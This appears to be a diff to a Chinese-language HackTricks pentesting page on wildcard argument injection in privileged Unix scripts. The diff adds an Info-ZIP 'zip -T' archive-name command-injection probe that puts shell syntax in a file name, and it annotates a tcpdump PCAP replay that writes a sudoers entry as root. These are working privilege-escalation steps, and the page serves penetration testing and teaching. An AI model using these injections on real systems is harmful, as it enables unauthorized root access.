@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> 通配符（又称 *glob*）**参数注入**发生于特权脚本运行 Unix 二进制程序（例如 `tar`、`chown`、`rsync`、`zip`、`7z` 等），并使用未加引号的通配符（如 `*`）时。  
-> 由于 shell 会在执行二进制程序**之前**展开通配符， 能够在工作目录中创建文件的攻击者可以构造以 `-` 开头的文件名，使其被解析为**选项而非数据**， 从而暗中注入任意标志，甚至命令。<sup>[[6]](#references)</sup>
-> 本页汇集了 2023 至 2025 年最实用的原语、最新研究和现代检测方法。
+> 通配符（又称 *glob*）**参数注入**会在特权脚本运行 Unix 二进制程序时发生，例如 `tar`、`chown`、`rsync`、`zip`、`7z` 等，并使用未加引号的通配符（如 `*`）。  
+> 由于 shell 会在执行二进制程序**之前**展开通配符， 能够在工作目录中创建文件的攻击者可以构造以 `-` 开头的文件名，使其被解释为**选项而非数据**， 从而悄悄注入任意标志，甚至命令。<sup>[[6]](#references)</sup>
+> 本页汇集了实用的利用原语和截至 2026 年的最新研究。
+
+有关特权任务的发现，请参阅[cron 和 systemd 定时器](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md)。有关特定于守护进程的 rsync 暴露情况，请参阅[rsync 渗透测试](../../network-services-pentesting/873-pentesting-rsync.md)。
 
 ## <span class="translation-source-anchor" id="chown--chmod"></span>更改所有者 / 更改权限
 
@@ -107,7 +109,24 @@ touch @root.txt                  # tells 7z to use root.txt as file list
 
 ## zip
 
-当应用程序将用户可控的文件名传递给 `zip` 时（通过通配符，或在未使用 `--` 的情况下枚举名称），有两种非常实用的利用方式。<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Info-ZIP `zip -T` 中的归档文件名注入
+
+当特权包装程序使用 `zip -T` **测试攻击者命名的归档文件** 时，还存在另一个注入点；即使包装程序将该名称作为一个带引号的参数传递，且从未展开 `*`，也无法避免。受影响的 Unix 版 Info-ZIP 会将归档文件路径名插入用于调用测试器的命令中。归档文件**文件名**中的 shell 元字符（而非归档条目，也不是注入的 `-TT` 选项）随后可能以包装程序的身份执行。<sup>[[19]](#references)[[20]](#references)</sup>
+
+请检查已安装软件包的补丁状态：Debian 已在 `zip` 3.0-16 中修复此问题，供应商的回移补丁可能对应不同版本。原始报告指出，macOS 的 `zip` 版本不受影响。<sup>[[19]](#references)[[21]](#references)</sup>
+
+在受影响版本的临时测试目录中，此无害探测会创建一个文件名中包含 shell 语法的归档文件，然后要求 `zip -T` 对其进行测试。标记文件表明测试器命令已由 shell 解释执行；这**并不**要求控制归档文件的内容，只需创建一个有效的归档文件即可。<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>类似选项的成员文件名
+
+当应用程序将用户控制的文件名传递给 `zip`（通过通配符，或在不使用 `--` 的情况下枚举名称）时，还有另外两种实用的基本方法。这些方法要求控制作为 *成员* 传递的参数，而不是归档路径名。<sup>[[2]](#references)[[3]](#references)</sup>
 
 - 通过测试钩子实现 RCE：`-T` 启用“测试归档”，而 `-TT <cmd>` 可将测试器替换为任意程序（长选项形式：`--unzip-command <cmd>`）。如果能够注入以 `-` 开头的文件名，请将标志拆分到不同文件名中，以便短选项解析正常工作。<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- 通过 `-r` 重放精心构造的 PCAP 文件来写入任意内容（例如，添加一行 sudoers 配置）。<sup>[[3]](#references)[[18]](#references)</sup>
+- 通过重放精心构造的捕获文件，使用 `-r` 执行 PCAP 格式写入。`-w` 输出包含二进制 PCAP 标头，因此它**不是**通用的、可精确写入任意字节的方法。不过，sudoers 这样的文本使用方即使因标头语法无效而拒绝它，仍可能接受后续的载荷行；依赖这种写入方式之前，请先确认该使用方的行为。<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>创建一个包含确切 ASCII 载荷的 PCAP，并以 root 身份将其写入文件</summary>
+<summary>重放包含 sudoers 行的 PCAP 文件</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>参考资料
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` 手册](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) 手册](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP 测试选项命令注入](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Info-ZIP 测试选项命令注入披露](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Info-ZIP 命令注入修复](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
